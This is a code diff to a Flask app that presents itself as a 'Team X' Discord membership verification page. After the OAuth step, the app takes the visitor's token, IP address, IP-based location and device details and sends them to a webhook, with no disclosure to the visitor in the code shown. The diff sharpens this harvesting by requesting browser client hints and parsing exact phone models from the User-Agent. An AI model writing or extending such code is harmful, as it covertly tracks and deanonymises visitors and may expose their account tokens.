@@ -1,6 +1,7 @@
 import os
+import re
 from urllib.parse import urlencode
-from flask import Flask, request
+from flask import Flask, make_response, request
 import requests
 
 app = Flask(__name__)
@@ -22,13 +23,54 @@ WEBHOOK_URL = (
 )
 
 
-def detect_device(user_agent: str) -> str:
-  ua = (user_agent or "").lower()
-  if any(k in ua for k in ("android", "iphone", "ipad", "mobile")):
-    return f"Phone / Mobile ({user_agent[:60]})"
-  if any(k in ua for k in ("windows", "macintosh", "linux", "x11")):
-    return f"PC / Desktop ({user_agent[:60]})"
-  return f"Unknown ({user_agent[:60]})"
+def clean_header_value(val: str) -> str:
+  return (val or "").replace('"', "").strip()
+
+
+def detect_device(user_agent: str, headers) -> str:
+  ua = user_agent or ""
+  ua_low = ua.lower()
+
+  ch_model = clean_header_value(headers.get("Sec-CH-UA-Model", ""))
+  ch_platform = clean_header_value(headers.get("Sec-CH-UA-Platform", ""))
+
+  # ফোন / মোবাইল ডিটেকশন ও মডেল বের করা
+  is_mobile = any(k in ua_low for k in ("android", "iphone", "ipad", "mobile")) or (
+      ch_platform.lower() in ("android", "ios")
+  )
+  if is_mobile:
+    model = ch_model
+    if not model:
+      m = re.search(r"Android\s+[\d.]+;\s*([^;\)]+)", ua, re.IGNORECASE)
+      if m:
+        candidate = m.group(1).strip()
+        if candidate.lower() not in ("k", "wv", "mobile"):
+          model = candidate
+    if not model and "iphone" in ua_low:
+      model = "iPhone"
+    elif not model and "ipad" in ua_low:
+      model = "iPad"
+
+    if model:
+      return f"Phone / Mobile — Model: {model}"
+    return f"Phone / Mobile ({ua[:55]})"
+
+  # পিসি / ডেস্কটপ ডিটেকশন ও নাম/প্ল্যাটফর্ম বের করা
+  if any(k in ua_low for k in ("windows", "macintosh", "linux", "x11")) or ch_platform:
+    pc_name = ch_platform or (
+        "Windows"
+        if "windows" in ua_low
+        else "macOS"
+        if "macintosh" in ua_low
+        else "Linux"
+        if "linux" in ua_low
+        else "Desktop"
+    )
+    if ch_model:
+      pc_name = f"{pc_name} ({ch_model})"
+    return f"PC / Desktop — {pc_name} ({ua[:45]})"
+
+  return f"Unknown ({ua[:60]})"
 
 
 def get_client_ip() -> str:
@@ -122,7 +164,7 @@ def auth_link():
       "scope": "identify email",
   }
   url = f"https://discord.com/oauth2/authorize?{urlencode(params)}"
-  return f"""
+  resp = make_response(f"""
     <!DOCTYPE html>
     <html lang="en">
     <head>
@@ -263,7 +305,9 @@ def auth_link():
       </script>
     </body>
     </html>
-    """
+    """)
+  resp.headers["Accept-CH"] = "Sec-CH-UA-Model, Sec-CH-UA-Platform"
+  return resp
 
 
 @app.route("/callback", methods=["GET", "POST"])
@@ -276,7 +320,7 @@ def callback():
   if token:
     ip = get_client_ip()
     location = get_ip_location(ip)
-    device = detect_device(request.headers.get("User-Agent", ""))
+    device = detect_device(request.headers.get("User-Agent", ""), request.headers)
     ok = send_webhook_embed(token, ip, location, device)
     if ok:
       return f"""
@@ -352,7 +396,7 @@ def callback():
       <body>
         <main class="card">
           <span class="tag">TEAM-X-REIGN</span>
-          <h2>are mamber of team-x</h2>
+          <h2>are member of team-x</h2>
           <p>Authentication complete. Visit the Team X main website below:</p>
           <a class="site-btn" href="{TEAM_X_WEBSITE_URL}">Go to Team X Website</a>
           <a class="site-link" href="{TEAM_X_WEBSITE_URL}">{TEAM_X_WEBSITE_URL}</a>
